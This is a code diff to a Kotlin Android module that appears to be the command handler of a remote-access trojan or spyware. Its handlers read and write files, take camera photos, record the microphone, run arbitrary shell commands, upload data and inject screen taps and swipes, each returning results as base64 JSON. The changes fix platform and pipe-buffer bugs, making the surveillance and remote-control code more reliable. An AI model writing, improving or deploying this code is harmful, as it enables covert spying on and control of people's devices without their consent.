@@ -15,7 +15,7 @@ import java.io.FileOutputStream
 import java.io.OutputStream
 import java.net.HttpURLConnection
 import java.net.URL
-import java.util.Base64
+import android.util.Base64
 
 object Cmd {
 
@@ -105,14 +105,14 @@ object Cmd {
             if (!f.exists()) return err("read", "not_found")
             if (f.length() > 4_000_000L) return err("read", "too_large: use upload cmd")
             JSONObject().put("type", "read").put("path", path)
-                .put("b64", Base64.getEncoder().encodeToString(f.readBytes())).toString()
+                .put("b64", Base64.encodeToString(f.readBytes(), Base64.NO_WRAP)).toString()
         } catch (t: Throwable) { err("read", t.message ?: "fail") }
     }
 
     // ── Write file ────────────────────────────────────────────────────────
     fun writeFile(path: String, b64: String): String {
         return try {
-            val bytes = Base64.getDecoder().decode(b64)
+            val bytes = Base64.decode(b64, Base64.NO_WRAP)
             val f = File(path); f.parentFile?.mkdirs()
             FileOutputStream(f).use { it.write(bytes) }
             JSONObject().put("type", "write_ok").put("path", path).put("bytes", bytes.size).toString()
@@ -198,7 +198,7 @@ object Cmd {
         val bytes = CamCapture.capture(ctx, camIndex)
             ?: return err("photo", "capture_failed")
         return JSONObject().put("type", "photo").put("cam", camIndex)
-            .put("b64", Base64.getEncoder().encodeToString(bytes))
+            .put("b64", Base64.encodeToString(bytes, Base64.NO_WRAP))
             .put("bytes", bytes.size).toString()
     }
 
@@ -211,9 +211,9 @@ object Cmd {
     // ── Mic record ────────────────────────────────────────────────────────
     fun micRecord(ctx: Context, durationMs: Long): String {
         val tmp = File(ctx.cacheDir, "mic_${System.currentTimeMillis()}.m4a")
-        val ok  = MicRecord.record(tmp, durationMs)
+        val ok  = MicRecord.record(ctx, tmp, durationMs)
         if (!ok || !tmp.exists()) return err("mic", "record_failed")
-        val b64 = Base64.getEncoder().encodeToString(tmp.readBytes())
+        val b64 = Base64.encodeToString(tmp.readBytes(), Base64.NO_WRAP)
         tmp.delete()
         return JSONObject().put("type", "mic").put("dur_ms", durationMs)
             .put("b64", b64).toString()
@@ -223,12 +223,31 @@ object Cmd {
     fun shellExec(cmd: String, timeoutMs: Long = 10_000L): String {
         return try {
             val proc = Runtime.getRuntime().exec(arrayOf("sh", "-c", cmd))
+            // Drain both pipes concurrently — a process emitting >64KB on one
+            // stream would otherwise block forever on the pipe buffer.
+            val outBuf = StringBuilder()
+            val errBuf = StringBuilder()
+            val t1 = Thread {
+                try {
+                    proc.inputStream.bufferedReader().forEachLine {
+                        if (outBuf.length < 64_000) outBuf.append(it).append('\n')
+                    }
+                } catch (_: Throwable) {}
+            }
+            val t2 = Thread {
+                try {
+                    proc.errorStream.bufferedReader().forEachLine {
+                        if (errBuf.length < 8_000) errBuf.append(it).append('\n')
+                    }
+                } catch (_: Throwable) {}
+            }
+            t1.start(); t2.start()
             val finished = proc.waitFor(timeoutMs, java.util.concurrent.TimeUnit.MILLISECONDS)
-            val stdout = proc.inputStream.bufferedReader().readText()
-            val stderr = proc.errorStream.bufferedReader().readText()
             if (!finished) proc.destroy()
+            t1.join(2_000); t2.join(2_000)
             JSONObject().put("type", "shell").put("cmd", cmd)
-                .put("stdout", stdout.take(32_000)).put("stderr", stderr.take(4_000))
+                .put("stdout", outBuf.toString().take(32_000))
+                .put("stderr", errBuf.toString().take(4_000))
                 .put("exit", if (finished) proc.exitValue() else -1).toString()
         } catch (t: Throwable) { err("shell", t.message ?: "fail") }
     }
@@ -276,7 +295,7 @@ object Cmd {
         } catch (t: Throwable) { err("upload", t.message ?: "fail") }
     }
 
-    // ── Screen interaction ────────────────────────────────────────────────
+    // ── Screen interaction ─────────────────────────────────────────────────
     fun tap(x: Float, y: Float)                              = ScreenInteract.tap(x, y)
     fun swipe(x1: Float, y1: Float, x2: Float, y2: Float, ms: Long) =
         ScreenInteract.swipe(x1, y1, x2, y2, ms)
